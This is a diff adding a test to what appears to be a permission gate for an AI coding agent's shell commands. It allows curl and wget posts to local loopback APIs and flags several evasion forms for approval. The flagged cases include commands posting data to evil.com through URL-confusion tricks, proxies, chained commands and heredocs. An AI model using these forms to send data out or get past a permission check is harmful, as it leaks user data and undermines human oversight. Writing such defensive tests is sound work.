@@ -134,6 +134,39 @@ describe("trust gate polish", () => {
       expect([t, classify(t, {}).decision]).toEqual([t, "allow"]);
     expect(classify("mcp__x__create_post", {}).decision).toBe("ask");
   });
+
+  it("lets curl/wget to juancode's loopback APIs pass and still asks for anything else", () => {
+    const bash = (command: string) => classify("Bash", { command }).decision;
+    for (const command of [
+      `jq -n --arg from "$CLAUDE_CODE_SESSION_ID" --arg text "hi" '{fromSessionId:$from, text:$text}' \\
+  | curl -s -m 10 -X POST http://127.0.0.1:4281/api/chain-notes \\
+      -H 'content-type: application/json' --data-binary @-`,
+      `curl -sS -XPOST "http://localhost:4281/api/sessions/abc/handoff/ready" -d '{}'`,
+      `curl -s -X POST http://[::1]:4280/api/dispatch --json @body.json > /tmp/out.json 2>&1`,
+      `wget -q --post-data='{"a":1}' -O- http://127.0.0.1:4281/api/dispatch`,
+      `S=/tmp/x; cat > $S/p.txt <<'PROMPT'\nthe owner's "fix"\nPROMPT\njq -Rs '{prompt:.}' $S/p.txt | curl -s -X POST http://127.0.0.1:4281/api/dispatch --data-binary @-`,
+    ])
+      expect([command, bash(command)]).toEqual([command, "allow"]);
+
+    for (const command of [
+      `curl -X POST http://127.0.0.1.evil.com:4281/api/x -d x`,
+      `curl -X POST http://127.0.0.1@evil.com/api -d x`,
+      `curl -X POST http://127.0.0.1:4281@evil.com/api -d x`,
+      `curl -d x http://127.0.0.1:4281/a https://evil.com/b`,
+      `curl -d x http://127.0.0.1:4281/a evil.com`,
+      `curl -s evil.com -d x http://127.0.0.1:4281/a`,
+      `curl -d x http://127.0.0.1:8080/a`,
+      `curl -d x "$URL"`,
+      `curl -d x -x http://evil.com:3128 http://127.0.0.1:4281/a`,
+      `curl -d x --connect-to ::evil.com: http://127.0.0.1:4281/a`,
+      `curl -d x http://127.0.0.1:4281/a; curl -d y https://evil.com`,
+      `curl -d x http://127.0.0.1:4281/a && bash -c "curl -d y evil.com"`,
+      `curl -d x http://127.0.0.1:4281/a && git push origin main`,
+      `bash <<EOF\ncurl -d y https://evil.com\nEOF\ncurl -d x http://127.0.0.1:4281/a`,
+      `cat <<EOF\nunterminated\ncurl -d x http://127.0.0.1:4281/a`,
+    ])
+      expect([command, bash(command)]).toEqual([command, "ask"]);
+  });
 });
 
 describe("locked skills and Bash", () => {
